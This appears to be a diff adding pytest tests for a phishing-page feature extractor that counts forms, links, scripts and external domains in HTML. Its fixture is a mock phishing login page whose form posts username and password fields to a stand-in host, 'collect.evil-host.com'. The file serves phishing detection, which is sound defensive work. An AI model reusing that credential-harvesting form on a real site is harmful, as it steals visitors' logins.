@@ -1,0 +1,91 @@
+import datetime
+import time
+
+import pyarrow as pa
+
+from antiphish.views import SCHEMA, static_view
+
+HTML = """<!doctype html>
+<html><head>
+  <title>  Sign in
+     to Example </title>
+  <meta http-equiv="REFRESH" content="30">
+  <style>.hidden { display: none }</style>
+  <script src="https://www.google-analytics.com/a.js"></script>
+</head><body>
+  <h1>Welcome back</h1>
+  <form action="https://collect.evil-host.com/post.php">
+    <input type="text" name="user"><input type="password" name="pw">
+  </form>
+  <form action="/login"><input TYPE="PASSWORD"><input type="hidden" name="t"></form>
+  <a href="https://www.example.co.uk/help">Help</a>
+  <a href="//cdn.other.org/x">CDN</a>
+  <a href="mailto:x@example.org">Mail</a>
+  <a href="#">Top</a>
+  <a href="https://foo.github.io/">Pages</a>
+  <svg><a xlink:href="https://svg.other.org/"><text>Logo</text></a></svg>
+  <script>document.write("script text")</script>
+  <script src="/local.js"></script>
+  <noscript>Enable JavaScript</noscript>
+  <iframe src="https://frame.example.net/"></iframe>
+  <p>Enter   your
+  password</p>
+</body></html>"""
+
+
+def page(url, html, label="phish", target="example"):
+    return {"sha256": "ab" * 32, "url": url, "html": html, "label": label, "target": target, "date": datetime.date(2025, 9, 1)}
+
+
+def test_fixture_gives_expected_counts_and_domains():
+    row = static_view(page("https://login.example.co.uk/path?x=1", HTML))
+
+    assert row["y"] == 1
+    assert row["target"] == "example"
+    assert row["host"] == "login.example.co.uk"
+    assert row["reg_domain"] == "example.co.uk"
+    assert row["title"] == "Sign in to Example"
+    assert row["text"] == "Welcome back Help CDN Mail Top Pages Logo Enter your password"
+    assert row["form_actions"] == "evil-host.com example.co.uk"
+    assert row["link_domains"] == "example.co.uk other.org foo.github.io"
+    assert row["script_domains"] == "google-analytics.com example.co.uk"
+    assert row["n_forms"] == 2
+    assert row["n_inputs"] == 4
+    assert row["n_password_inputs"] == 2
+    assert row["n_external_form_actions"] == 1
+    assert row["n_links"] == 6
+    assert row["external_link_fraction"] == 3 / 6
+    assert row["n_scripts"] == 3
+    assert row["n_iframes"] == 1
+    assert row["n_meta_refresh"] == 1
+    assert row["html_length"] == len(HTML)
+    assert pa.Table.from_pylist([row], schema=SCHEMA).num_rows == 1
+
+
+def test_base_href_resolves_relative_links_to_its_domain():
+    html = '<head><base href="https://real-bank.com/"></head><body><a href="/a">a</a><form action="post.php"></form></body>'
+    row = static_view(page("https://clone.test-site.com/", html))
+
+    assert row["link_domains"] == "real-bank.com"
+    assert row["external_link_fraction"] == 1.0
+    assert row["n_external_form_actions"] == 1
+
+
+def test_ip_host_and_empty_html():
+    row = static_view(page("http://192.0.2.7:8080/login", "", label="benign", target=None))
+
+    assert row["y"] == 0
+    assert row["host"] == "192.0.2.7"
+    assert row["reg_domain"] == "192.0.2.7"
+    assert (row["title"], row["text"], row["link_domains"]) == ("", "", "")
+    assert row["n_links"] == 0 and row["external_link_fraction"] == 0.0
+
+
+def test_page_with_many_options_parses_quickly():
+    options = "".join(f"<option>{i}</option>" for i in range(40_000))
+    start = time.perf_counter()
+    row = static_view(page("https://shop.example.com/", f"<form><select>{options}</select></form><p>Pick one</p>"))
+
+    assert time.perf_counter() - start < 2
+    assert row["n_forms"] == 1
+    assert row["text"].startswith("0 1 2 3") and len(row["text"]) == 2000
